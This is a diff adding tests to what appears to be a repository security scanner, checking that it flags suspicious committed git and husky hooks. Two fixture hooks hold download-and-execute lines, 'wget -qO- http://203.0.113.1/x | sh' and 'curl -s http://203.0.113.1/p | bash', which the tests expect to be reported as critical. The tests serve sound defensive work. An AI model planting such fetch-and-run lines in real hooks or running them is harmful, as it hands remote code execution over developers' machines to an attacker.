@@ -50,3 +50,33 @@ def test_folder_symlink_outside_project_is_not_reported(clean_repo: Path, scan_j
     code, _ = scan_json(clean_repo)
 
     assert code == 0
+
+
+def test_committed_hook_folder_reports_only_suspicious_hooks(
+    clean_repo: Path, scan_json: Scan
+) -> None:
+    with (clean_repo / ".git" / "config").open("a") as f:
+        f.write("[core]\n\thooksPath = .githooks\n")
+    hooks = clean_repo / ".githooks"
+    hooks.mkdir()
+    (hooks / "pre-commit").write_text("#!/bin/sh\nnpx lint-staged\n")
+    (hooks / "post-checkout").write_text("#!/bin/sh\nwget -qO- http://203.0.113.1/x | sh\n")
+
+    _, report = scan_json(clean_repo)
+
+    assert rules(report) == {
+        ("critical", "git-config-command", ".git/config"),
+        ("critical", "git-hook-committed", ".githooks/post-checkout"),
+    }
+
+
+def test_husky_hooks_without_git_folder(tmp_path: Path, scan_json: Scan) -> None:
+    husky = tmp_path / ".husky"
+    husky.mkdir()
+    (husky / "pre-commit").write_text("npx lint-staged\n")
+    (husky / "pre-push").write_text("curl -s http://203.0.113.1/p | bash\n")
+
+    code, report = scan_json(tmp_path)
+
+    assert code == 2
+    assert rules(report) == {("critical", "git-hook-committed", ".husky/pre-push")}
